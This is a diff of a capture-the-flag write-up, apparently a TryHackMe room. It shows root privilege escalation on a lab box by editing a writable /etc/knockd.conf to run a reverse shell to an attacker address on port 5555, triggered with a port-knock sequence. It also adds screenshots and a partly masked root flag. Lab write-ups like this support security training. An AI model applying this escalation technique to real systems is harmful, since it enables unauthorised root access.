@@ -375,14 +375,18 @@ sudo -l
 ```
 ### 📸 Proof of Concept (PoC):
 ![Checking sudo privileges for user dev1](./PoC/Screenshot_18.png)
-*Figure 3: Output of `sudo -l` confirming `dev1` can run `/etc/init.d/knockd` with root privileges.*
+*Figure 19: Output of `sudo -l` confirming `dev1` can run `/etc/init.d/knockd` with root privileges.*
 
 ---
 
 ### 2. Abusing `knockd.conf` for Command Execution
 Because `/etc/knockd.conf` was writable by `dev1` (or the `knockd` group) and the `knockd` service runs as `root`, the `[openSSH]` command directive was modified to execute a reverse shell pointing back to the attacker machine (`192.168.132.225`) on port `5555`.
-
-```ini
+```bash
+cd /etc
+ls 
+nano /etc/knockd.conf
+```
+```bash
 [openSSH]
         sequence    = 5020,6120,7340
         seq_timeout = 15
@@ -391,8 +395,10 @@ Because `/etc/knockd.conf` was writable by `dev1` (or the `knockd` group) and th
 ```
 
 ### 📸 Proof of Concept (PoC):
+![Modifying /etc/knockd.conf with a bash reverse shell payload](./PoC/Screenshot_30.png)
+![Modifying /etc/knockd.conf with a bash reverse shell payload](./PoC/Screenshot_29.png)
 ![Modifying /etc/knockd.conf with a bash reverse shell payload](./PoC/Screenshot_20.png)
-*Figure 4: Injecting a Bash reverse shell payload into the `[openSSH]` section of `/etc/knockd.conf`.*
+*Figure 20: Injecting a Bash reverse shell payload into the `[openSSH]` section of `/etc/knockd.conf`.*
 
 ---
 
@@ -418,8 +424,14 @@ Once the reverse shell connected, the root flag was retrieved from `/root/root.t
 cd /root && cat root.txt
 ```
 
-![Triggering root reverse shell via knock and capturing root.txt](PoC/figure_root_shell_flag.png)
-*Figure 5: Triggering the modified knock sequence to obtain a `root` shell and read `root.txt`.*
+***Root Flag*** THM{9dcb607e3134867******************}
+
+
+### 📸 Proof of Concept (PoC):
+![Triggering root reverse shell via knock and capturing root.txt](./PoC/Screenshot_24.png)
+*Figure 21: Triggering the modified knock sequence to obtain a `root` shell and read `root.txt`.*
+![Triggering root reverse shell via port knocking and capturing root.txt](./PoC/Screenshot_21.png)
+*Figure 22: Triggering the port knocking sequence (`5020 6120 7340`) using `knock` to gain a `root` reverse shell on Netcat (`port 5555`) and reading `root.txt`.*
 
 ---
 
